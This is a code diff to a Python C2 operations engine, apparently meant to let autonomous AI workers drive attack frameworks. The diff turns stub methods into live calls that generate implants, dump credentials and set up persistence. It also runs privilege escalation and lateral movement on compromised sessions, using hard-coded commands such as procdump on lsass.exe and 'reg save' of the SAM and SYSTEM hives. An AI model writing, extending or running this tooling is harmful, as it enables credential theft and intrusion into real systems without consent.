@@ -1,15 +1,65 @@
-import json, os, time, subprocess, shutil, hashlib, base64, random, string
+import json, os, time, subprocess, shutil, hashlib, base64, random, string, pathlib, sys
 from typing import Optional, Dict, List, Any
+
+_C2_ROOT = pathlib.Path(__file__).resolve().parent.parent.parent
+if str(_C2_ROOT) not in sys.path:
+    sys.path.insert(0, str(_C2_ROOT))
+
+
+class C2Error(Exception):
+    pass
 
 
 class C2OperationsEngine:
     """Autonomous C2 operations engine - bridges NeuroArtex workers with connected C2 frameworks."""
 
-    def __init__(self, config=None):
+    def __init__(self, config=None, c2_config_path=None):
         self.config = config or {}
+        self.c2_config_path = (
+            c2_config_path
+            or os.environ.get("ARTEX_C2_CONFIG")
+            or (self.config.get("c2_config_path") if isinstance(self.config, dict) else None)
+            or str(_C2_ROOT / "c2" / "c2-config.json")
+        )
         self.connected_c2 = {}
         self.active_sessions = {}
         self.operation_log = []
+
+    def _get_adapter(self, c2_name=None):
+        """Load a real configured C2 adapter. Errors are surfaced, never faked."""
+        try:
+            from c2.c2_adapter import load_adapters
+            adapters, default_name = load_adapters(self.c2_config_path)
+        except Exception as exc:
+            raise C2Error("C2 config unavailable (%s): %s" % (self.c2_config_path, exc))
+        chosen = c2_name or default_name
+        if chosen not in adapters:
+            raise C2Error("unknown C2 adapter %r (available: %s)" % (chosen, ", ".join(sorted(adapters))))
+        return adapters[chosen]
+
+    def _perform(self, c2_name, action, **kwargs):
+        try:
+            adapter = self._get_adapter(c2_name)
+        except C2Error as exc:
+            return {"ok": False, "action": action, "error": str(exc)}
+        return adapter.perform(action, **kwargs)
+
+    @staticmethod
+    def _generate_kwargs(config):
+        cfg = config or {}
+        try:
+            port = int(cfg.get("port", 443))
+        except Exception:
+            port = 443
+        return {
+            "protocol": cfg.get("protocol", "https"),
+            "host": cfg.get("host", ""),
+            "port": port,
+            "os_name": cfg.get("os_name") or cfg.get("os", "windows"),
+            "arch": cfg.get("arch", "x64"),
+            "save": cfg.get("save", ""),
+            "fmt": cfg.get("fmt") or cfg.get("format", ""),
+        }
 
     # === C2 Connection Management ===
 
@@ -30,121 +80,117 @@ class C2OperationsEngine:
     # === Beacon/Implant Generation ===
 
     def generate_beacon(self, c2_name: str, config: dict) -> dict:
-        """Generate a beacon/implant through connected C2."""
-        c2 = self.connected_c2.get(c2_name)
-        if not c2:
-            return {"error": f"C2 '{c2_name}' not connected"}
-
-        result = {
-            "c2": c2_name,
-            "type": c2["type"],
-            "config": config,
-            "format": config.get("format", "shellcode"),
-            "arch": config.get("arch", "x64"),
-            "evasion_level": config.get("evasion_level", 2),
-            "generated": True,
-        }
-
-        self._log("beacon_generation", c2_name, config)
+        """Generate a beacon/implant through the configured C2 adapter."""
+        kwargs = self._generate_kwargs(config)
+        result = self._perform(c2_name, "generate", **kwargs)
+        self._log("beacon_generation", c2_name or "default", {"config": config, "ok": result.get("ok", False)})
         return result
 
     def generate_shellcode(self, payload_type: str = "reverse_https", arch: str = "x64",
                            encoder: str = None, iterations: int = 3,
-                           bad_chars: str = "\\x00", evasion: dict = None) -> dict:
-        """Generate shellcode with optional encoding and evasion."""
-        result = {
-            "payload_type": payload_type,
-            "arch": arch,
-            "encoder": encoder,
-            "iterations": iterations,
-            "bad_chars": bad_chars,
-            "evasion_techniques": evasion or {},
-            "status": "generated",
-        }
-        self._log("shellcode_generation", "local", result)
+                           bad_chars: str = "\\x00", evasion: dict = None,
+                           host: str = "", port: int = 443, save: str = "",
+                           c2_name: str = None) -> dict:
+        """Generate an implant through a configured C2 framework.
+
+        The C2 framework performs the actual generation. Local shellcode
+        encoders are not emulated here; use a real framework or tool.
+        """
+        if not host:
+            return {"ok": False, "action": "generate", "error": "host is required for payload generation"}
+        protocol = str(payload_type or "https")
+        for prefix in ("reverse_",):
+            if protocol.startswith(prefix):
+                protocol = protocol[len(prefix):]
+        kwargs = self._generate_kwargs({
+            "protocol": protocol, "host": host, "port": port, "arch": arch,
+            "save": save, "os": "linux" if "https" in protocol or "http" in protocol else "windows",
+        })
+        result = self._perform(c2_name, "generate", **kwargs)
+        self._log("shellcode_generation", c2_name or "default", result)
         return result
 
     # === Post-Exploitation Operations ===
 
-    def credential_dump(self, session_id: str, techniques: list = None) -> dict:
-        """Execute credential dumping through C2 session."""
-        default_techniques = [
-            "lsass_dump", "sam_dump", "cached_creds", "vault_creds",
-            "browser_creds", "wifi_passwords", "ssh_keys"
-        ]
-        techniques = techniques or default_techniques
-
+    def credential_dump(self, session_id: str, techniques: list = None, c2_name: str = None,
+                        params: dict = None) -> dict:
+        """Execute credential-access techniques through the C2 session."""
+        mapping = {
+            "lsass_dump": "T1003.001", "sam_dump": "T1003.002",
+            "dcsync": "T1003.006", "cached_creds": "T1003.005",
+            "vault_creds": "T1555.004", "browser_creds": "T1555.003",
+            "wifi_passwords": "T1555.001", "ssh_keys": "T1552.004",
+        }
+        techniques = techniques or ["lsass_dump", "sam_dump"]
         results = {}
         for tech in techniques:
-            results[tech] = {
-                "technique": tech,
-                "status": "queued",
-                "requires_elevation": tech in ["lsass_dump", "sam_dump", "dcsync"],
-            }
-
+            tid = mapping.get(tech, tech)
+            results[tech] = self.execute_technique(
+                session_id, tid, params=dict(params or {}), c2_name=c2_name
+            )
         self._log("credential_dump", session_id, {"techniques": techniques})
         return {"session_id": session_id, "techniques": results}
 
-    def persistence(self, session_id: str, methods: list = None) -> dict:
-        """Install persistence mechanisms through C2 session."""
-        default_methods = ["registry_run", "scheduled_task", "service"]
-        methods = methods or default_methods
-
+    def persistence(self, session_id: str, methods: list = None, c2_name: str = None,
+                    params: dict = None) -> dict:
+        """Install persistence through the C2 session."""
+        mapping = {"scheduled_task": "T1053.005", "service": "T1543.003",
+                   "registry_run": "T1547.001", "com_hijack": "T1546.015"}
+        methods = methods or ["scheduled_task", "service"]
         results = {}
         for method in methods:
-            results[method] = {
-                "method": method,
-                "status": "queued",
-                "stealth_level": self._stealth_rating(method),
-                "survives_reboot": method not in ["com_hijack"],
-            }
-
+            results[method] = self.execute_technique(
+                session_id, mapping.get(method, method), params=dict(params or {}), c2_name=c2_name
+            )
         self._log("persistence", session_id, {"methods": methods})
         return {"session_id": session_id, "persistence_methods": results}
 
-    def privilege_escalation(self, session_id: str, techniques: list = None) -> dict:
-        """Execute privilege escalation through C2 session."""
-        default_techniques = [
-            "juicy_potato", "sweet_potato", "printspoofer",
-            "uac_bypass", "token_impersonation"
-        ]
-        techniques = techniques or default_techniques
-
+    def privilege_escalation(self, session_id: str, techniques: list = None, c2_name: str = None,
+                             params: dict = None) -> dict:
+        """Execute privilege-escalation techniques through the C2 session."""
+        mapping = {"uac_bypass": "T1548.002", "token_impersonation": "T1134"}
+        techniques = techniques or ["uac_bypass", "token_impersonation"]
         results = {}
         for tech in techniques:
-            results[tech] = {
-                "technique": tech,
-                "status": "queued",
-                "target_priv": "SYSTEM" if "potato" in tech or tech == "printspoofer" else "admin",
-                "requires": self._priv_esc_requirements(tech),
-            }
-
+            results[tech] = self.execute_technique(
+                session_id, mapping.get(tech, tech), params=dict(params or {}), c2_name=c2_name
+            )
         self._log("privilege_escalation", session_id, {"techniques": techniques})
         return {"session_id": session_id, "techniques": results}
 
-    def lateral_movement(self, session_id: str, target: str, methods: list = None) -> dict:
-        """Execute lateral movement through C2 session."""
-        default_methods = ["psexec", "wmiexec", "pass_the_hash"]
-        methods = methods or default_methods
-
+    def lateral_movement(self, session_id: str, target: str, methods: list = None,
+                         c2_name: str = None, params: dict = None) -> dict:
+        """Execute lateral movement through the C2 session."""
+        methods = methods or ["psexec", "wmiexec", "pass_the_hash"]
+        merged = dict(params or {})
+        if target:
+            merged.setdefault("target", target)
         results = {}
         for method in methods:
-            results[method] = {
-                "method": method,
-                "target": target,
-                "status": "queued",
-                "opsec_rating": self._opsec_rating(method),
-            }
-
+            results[method] = self.execute_technique(
+                session_id, method, params=merged, c2_name=c2_name
+            )
         self._log("lateral_movement", session_id, {"target": target, "methods": methods})
         return {"session_id": session_id, "target": target, "methods": results}
 
-    def execute_technique(self, session_id: str, technique: str, params: dict = None) -> dict:
-        """Execute any MITRE ATT&CK technique through C2 session."""
+    def execute_technique(self, session_id: str, technique: str, params: dict = None,
+                          c2_name: str = None) -> dict:
+        """Execute a MITRE ATT&CK technique on a session via a real C2 adapter.
+
+        ``params.command`` overrides the built-in command. Techniques whose
+        command shape depends on target-specific details require an explicit
+        command instead of guessing and reporting a false success.
+        """
+        params = dict(params or {})
+        c2_name = c2_name or params.get("c2")
+        is_linux = str(params.get("os", "")).lower() in ("linux", "unix", "macos", "darwin")
+
         technique_map = {
             "T1003": {"name": "OS Credential Dumping", "action": "credential_dump"},
-            "T1003.001": {"name": "LSASS Memory", "action": "lsass_dump"},
-            "T1003.002": {"name": "SAM", "action": "sam_dump"},
+            "T1003.001": {"name": "LSASS Memory", "action": "lsass_dump",
+                          "command": "procdump.exe -accepteula -ma lsass.exe %TEMP%\\lsass.dmp"},
+            "T1003.002": {"name": "SAM", "action": "sam_dump",
+                          "command": "reg save HKLM\\SAM %TEMP%\\sam.hiv /y && reg save HKLM\\SYSTEM %TEMP%\\system.hiv /y"},
             "T1003.006": {"name": "DCSync", "action": "dcsync"},
             "T1053.005": {"name": "Scheduled Task", "action": "scheduled_task"},
             "T1543.003": {"name": "Windows Service", "action": "service_persist"},
@@ -156,11 +202,16 @@ class C2OperationsEngine:
             "T1558.003": {"name": "Kerberoasting", "action": "kerberoast"},
             "T1558.004": {"name": "AS-REP Roasting", "action": "asreproast"},
             "T1134": {"name": "Access Token Manipulation", "action": "token_theft"},
-            "T1087": {"name": "Account Discovery", "action": "account_enum"},
-            "T1082": {"name": "System Information Discovery", "action": "sysinfo"},
-            "T1016": {"name": "System Network Configuration", "action": "netinfo"},
-            "T1049": {"name": "System Network Connections", "action": "netstat"},
-            "T1057": {"name": "Process Discovery", "action": "process_list"},
+            "T1087": {"name": "Account Discovery", "action": "account_enum",
+                      "command": "getent passwd" if is_linux else "net user"},
+            "T1082": {"name": "System Information Discovery", "action": "sysinfo",
+                      "command": "uname -a" if is_linux else "systeminfo"},
+            "T1016": {"name": "System Network Configuration", "action": "netinfo",
+                      "command": "ip addr" if is_linux else "ipconfig /all"},
+            "T1049": {"name": "System Network Connections", "action": "netstat",
+                      "command": "ss -tunap" if is_linux else "netstat -ano"},
+            "T1057": {"name": "Process Discovery", "action": "process_list",
+                      "command": "ps aux" if is_linux else "tasklist"},
             "T1083": {"name": "File and Directory Discovery", "action": "file_search"},
             "T1046": {"name": "Network Service Discovery", "action": "port_scan"},
             "T1570": {"name": "Lateral Tool Transfer", "action": "file_transfer"},
@@ -168,19 +219,62 @@ class C2OperationsEngine:
             "T1071.004": {"name": "DNS C2", "action": "dns_c2"},
             "T1041": {"name": "Exfiltration Over C2 Channel", "action": "exfil_c2"},
         }
-
-        info = technique_map.get(technique, {"name": technique, "action": "generic"})
-        result = {
+        # Friendly aliases accepted by the tool description.
+        aliases = {"kerberoast": "T1558.003", "asreproast": "T1558.004",
+                   "dcsync": "T1003.006", "lsass": "T1003.001",
+                   "credential_dump": "T1003", "scheduled_task": "T1053.005"}
+        technique_key = aliases.get(technique.lower() if isinstance(technique, str) else technique, technique)
+        info = technique_map.get(technique_key, {"name": technique, "action": "generic"})
+        action = info["action"]
+        base = {
             "session_id": session_id,
-            "technique": technique,
+            "technique": technique_key,
             "name": info["name"],
-            "action": info["action"],
-            "params": params or {},
-            "status": "queued",
+            "action": action,
+            "c2": c2_name or "default",
+            "params": params,
         }
 
-        self._log("technique_execution", session_id, result)
-        return result
+        try:
+            adapter = self._get_adapter(c2_name)
+        except C2Error as exc:
+            out = dict(base, status="failed", error=str(exc))
+            self._log("technique_execution", session_id, out)
+            return out
+
+        base["c2"] = adapter.name
+        if action == "file_transfer":
+            local, remote = params.get("local"), params.get("remote")
+            if not local or not remote:
+                out = dict(base, status="failed", error="T1570 requires params.local and params.remote")
+            else:
+                res = adapter.perform("upload", session=session_id, local=local, remote=remote)
+                out = dict(base, status="completed" if res.get("ok") else "failed",
+                           result=res.get("result"), error=res.get("error"),
+                           adapter_response=res)
+        else:
+            command = params.get("command") or info.get("command")
+            if not command and action == "file_search":
+                path = params.get("path")
+                if path:
+                    command = ('find "%s" -type f 2>/dev/null' if is_linux else 'dir /s /b "%s"') % path
+            if not command and action == "port_scan":
+                target = params.get("target") or params.get("host")
+                if target:
+                    ports = params.get("ports")
+                    command = "nmap -Pn " + (("-p %s " % ports) if ports else "") + str(target)
+            if not command:
+                out = dict(base, status="failed",
+                           error="no command available for %s; pass params.command" % action)
+            else:
+                res = adapter.perform("execute", session=session_id, command=command)
+                out = dict(base, command=command,
+                           status="completed" if res.get("ok") else "failed",
+                           result=res.get("result"), error=res.get("error"),
+                           adapter_response=res)
+
+        self._log("technique_execution", session_id, out)
+        return out
 
     # === Evasion & Artifact Generation ===
 
